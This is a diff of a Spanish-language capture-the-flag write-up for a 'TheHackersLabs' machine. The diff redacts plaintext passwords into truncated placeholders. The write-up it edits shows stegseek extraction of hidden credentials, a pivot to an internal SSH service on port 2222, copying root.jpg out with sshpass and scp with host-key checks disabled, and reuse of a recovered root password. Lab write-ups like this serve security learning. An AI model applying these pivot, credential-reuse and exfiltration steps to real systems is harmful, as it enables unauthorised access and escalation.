@@ -310,10 +310,10 @@ StegSeek 0.6 - [ https://github.com/RickdeJager/StegSeek ]
 === Pivote interno ===
 Hay un segundo SSH escuchando en la propia maquina (loopback):
   ssh <span class="hl">marylin</span>@127.0.0.1 -p 2222
-  password: <span class="hl">c0ld_brew_2026</span>
+  password: <span class="hl">c0ld_brew...</span>
 </pre>
 
-stegseek identifica datos incrustados mediante steghide con passphrase vacía y los extrae en segundos. El documento recuperado contiene las credenciales del servicio SSH interno detectado en la enumeración: usuario `marylin`, contraseña `c0ld_brew_2026`, puerto `127.0.0.1:2222`. La ausencia de `marylin` en el shadow del host confirma que la cuenta pertenece al contexto aislado.
+stegseek identifica datos incrustados mediante steghide con passphrase vacía y los extrae en segundos. El documento recuperado contiene las credenciales del servicio SSH interno detectado en la enumeración: usuario `marylin`, contraseña `c0ld_brew...`, puerto `127.0.0.1:2222`. La ausencia de `marylin` en el shadow del host confirma que la cuenta pertenece al contexto aislado.
 
 ## Movimiento lateral — Pivote hacia el SSH interno
 
@@ -353,7 +353,7 @@ El hostname del nuevo contexto (`TheHackersLabs`) y su `/etc/passwd` propio, don
 En el directorio personal de marylin se localiza `root.jpg`, de 62.477 bytes. Se exfiltra a través del túnel empleando `scp` sobre el propio servicio SSH interno:
 
 <pre class="term-log">
-<span class="cmd">$ sshpass -p 'c0ld_brew_2026' scp -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -P 2222 marylin@127.0.0.1:/home/marylin/root.jpg .</span>
+<span class="cmd">$ sshpass -p 'c0ld_brew...' scp -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -P 2222 marylin@127.0.0.1:/home/marylin/root.jpg .</span>
 <span class="cmd">$ md5sum root.jpg</span>
 <span class="hl">2f54c633c23f4c16a01f685398887656  root.jpg</span>
 
@@ -367,7 +367,7 @@ StegSeek 0.6 - [ https://github.com/RickdeJager/StegSeek ]
 <span class="cmd">$ cat root.jpg.out</span>
 === Escalada a root ===
 La contrasena de root de esta maquina es:
-  <span class="hl">T3mpl0Sh0l3R00t</span>
+  <span class="hl">T3mpl0Sh0l3...</span>
 Reutilizala para entrar como root por el mismo SSH:
   ssh root@127.0.0.1 -p 2222
 </pre>
